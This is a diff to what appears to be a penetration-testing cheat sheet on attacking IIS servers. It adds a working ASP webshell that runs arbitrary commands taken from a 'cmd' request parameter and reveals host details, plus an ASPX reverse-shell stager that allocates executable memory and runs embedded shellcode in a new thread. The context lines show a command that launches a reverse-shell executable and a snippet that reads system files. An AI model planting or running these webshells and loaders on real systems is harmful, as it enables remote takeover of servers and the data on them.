@@ -57,10 +57,95 @@ Call oS.Run("win.com cmd.exe /c c:\Inetpub\rev.exe",0,True)
 
 ```
 <%
-string path = @"C:\\Windows\\win.ini"; 
-string txt = System.IO.File.ReadAllText(path); 
-Response.Write(txt); 
+string path = @"C:\\Windows\\win.ini";
+string txt = System.IO.File.ReadAllText(path);
+Response.Write(txt);
 %>
+```
+
+* Webshell:
+
+From: [https://gist.github.com/magnologan/a805bfd00c4dd7ab40395dc2c8aaa53a](https://gist.github.com/magnologan/a805bfd00c4dd7ab40395dc2c8aaa53a)
+```
+<%
+Set oScript = Server.CreateObject("WSCRIPT.SHELL")
+Set oScriptNet = Server.CreateObject("WSCRIPT.NETWORK")
+Set oFileSys = Server.CreateObject("Scripting.FileSystemObject")
+Function getCommandOutput(theCommand)
+    Dim objShell, objCmdExec
+    Set objShell = CreateObject("WScript.Shell")
+    Set objCmdExec = objshell.exec(thecommand)
+    getCommandOutput = objCmdExec.StdOut.ReadAll
+end Function
+%>
+
+
+<HTML>
+<BODY>
+<FORM action="" method="GET">
+<input type="text" name="cmd" size=45 value="<%= szCMD %>">
+<input type="submit" value="Run">
+</FORM>
+<PRE>
+<%= "\\" & oScriptNet.ComputerName & "\" & oScriptNet.UserName %>
+<%Response.Write(Request.ServerVariables("server_name"))%>
+<p>
+<b>The server's port:</b>
+<%Response.Write(Request.ServerVariables("server_port"))%>
+</p>
+<p>
+<b>The server's software:</b>
+<%Response.Write(Request.ServerVariables("server_software"))%>
+</p>
+<p>
+<b>The server's software:</b>
+<%Response.Write(Request.ServerVariables("LOCAL_ADDR"))%>
+<% szCMD = request("cmd")
+thisDir = getCommandOutput("cmd /c" & szCMD)
+Response.Write(thisDir)%>
+</p>
+<br>
+</BODY>
+</HTML>
+```
+
+## ASPX
+
+With asx we can execute csharp code.
+
+* Basic comprobation of execution:
+
+```
+<%@ Page Language="C#" %>
+<script runat="server">
+</script>
+```
+
+* Revshell:
+
+```
+<%@ Page Language="C#" AutoEventWireup="true" %>
+<%@ Import Namespace="System.IO" %>
+<script runat="server">
+    private static Int32 MEM_COMMIT=0x1000;
+    private static IntPtr PAGE_EXECUTE_READWRITE=(IntPtr)0x40;
+
+    [System.Runtime.InteropServices.DllImport("kernel32")]
+    private static extern IntPtr VirtualAlloc(IntPtr lpStartAddr,UIntPtr size,Int32 flAllocationType,IntPtr flProtect);
+
+    [System.Runtime.InteropServices.DllImport("kernel32")]
+    private static extern IntPtr CreateThread(IntPtr lpThreadAttributes,UIntPtr dwStackSize,IntPtr lpStartAddress,IntPtr param,Int32 dwCreationFlags,ref IntPtr lpThreadId);
+
+    protected void Page_Load(object sender, EventArgs e)
+    {
+        byte[] buff = new byte[691] { 0xfc,0x48,0x83,0xe4,0xf0,... };
+
+        IntPtr valloc = VirtualAlloc(IntPtr.Zero,(UIntPtr)buff.Length,MEM_COMMIT, PAGE_EXECUTE_READWRITE);
+        System.Runtime.InteropServices.Marshal.Copy(buff,0,valloc,buff.Length);
+        IntPtr graLqi = IntPtr.Zero;
+        IntPtr thread = CreateThread(IntPtr.Zero,UIntPtr.Zero,valloc,IntPtr.Zero,0,ref graLqi);
+    }
+</script>
 ```
 
 ## .config RCE (IIS)
